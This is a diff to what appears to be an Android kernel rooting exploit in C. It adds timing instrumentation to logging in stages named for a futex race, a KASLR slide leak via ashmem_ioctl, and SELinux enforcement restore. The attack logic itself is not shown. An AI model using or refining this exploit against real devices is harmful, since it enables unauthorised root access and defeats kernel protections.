@@ -139,8 +139,22 @@ static int lm_listener = -1;
 static int g_krw_fd = -1;
 static int g_init_cred_pinned = -1;
 
+static uint64_t now_ms(void) {
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return (uint64_t)ts.tv_sec * 1000ull + (uint64_t)ts.tv_nsec / 1000000ull;
+}
+
+static uint64_t g_log_start_ms;
+
+static double elapsed_s(void) {
+    if (!g_log_start_ms)
+        g_log_start_ms = now_ms();
+    return (double)(now_ms() - g_log_start_ms) / 1000.0;
+}
+
 static void stage(const char *name) {
-    info("stage %s", name);
+    info("stage %s (+%.3fs)", name, elapsed_s());
 }
 
 static void __attribute__((noreturn)) hold_reclaim(const char *why) {
@@ -2468,6 +2482,7 @@ static int setup_apatch(void) {
 }
 
 static int run_stamp_cycle(void) {
+    uint64_t cycle_start = now_ms();
     pthread_t w, o, c;
     if (pthread_create(&w, NULL, waiter_fn, NULL) ||
         pthread_create(&o, NULL, owner_fn, NULL) ||
@@ -2494,6 +2509,8 @@ static int run_stamp_cycle(void) {
     int hit = g_stamp_hit;
     if (hit < 0 && g_probe_active)
         hit = find_reclaim_value(g_probe_off, g_probe_target) >= 0 ? 0 : -1;
+    info("stamp cycle %s in %.1f ms (%u probes)",
+         hit >= 0 ? "hit" : "miss", (double)(now_ms() - cycle_start), g_stamp_probes);
     return hit;
 }
 
@@ -2601,6 +2618,7 @@ static void kill_live_child(pid_t pid) {
 }
 
 static int run_kbase_stage(void) {
+    uint64_t stage_start = now_ms();
     g_futex_stage = 0;
     g_live_child_pid = 0;
     reset_stage_state();
@@ -2790,7 +2808,8 @@ static int run_kbase_stage(void) {
         return 2;
     }
     g_pgd_slide = slide;
-    good("kaslr slide 0x%llx (ashmem_ioctl runtime 0x%llx)", GL_A(slide), GL_A(val));
+    good("kaslr slide 0x%llx (ashmem_ioctl runtime 0x%llx) in %.1f ms",
+         GL_A(slide), GL_A(val), (double)(now_ms() - stage_start));
     return 1;
 }
 
@@ -2803,6 +2822,7 @@ int main(int argc, char **argv) {
         return root_su(1, argv);
 
     setvbuf(stderr, NULL, _IONBF, 0);
+    g_log_start_ms = now_ms();
     int no_shell = 0;
     int check_only = 0;
     int leak_only = 0;
@@ -3046,6 +3066,7 @@ int main(int argc, char **argv) {
 
     /* One-shot kbase runs in an isolated child process, so this process is
      * clean here. Keep stage 0 futex words and reset synchronization state. */
+    uint64_t root_start = now_ms();
     g_futex_stage = 0;
     reset_stage_state();
     if (!prepare_stack_stamp()) {
@@ -3161,6 +3182,7 @@ int main(int argc, char **argv) {
         int restored = restore_ashmem_misc_fops(afd);
         if (restored) {
             restore_selinux_enforcing(afd);
+            good("root stage finished in %.1f ms", (double)(now_ms() - root_start));
             return apatch_ok ? 0 : 7;
         }
         bad("ashmem fops restore failed; holding the reclaim with GhostLock daemon");
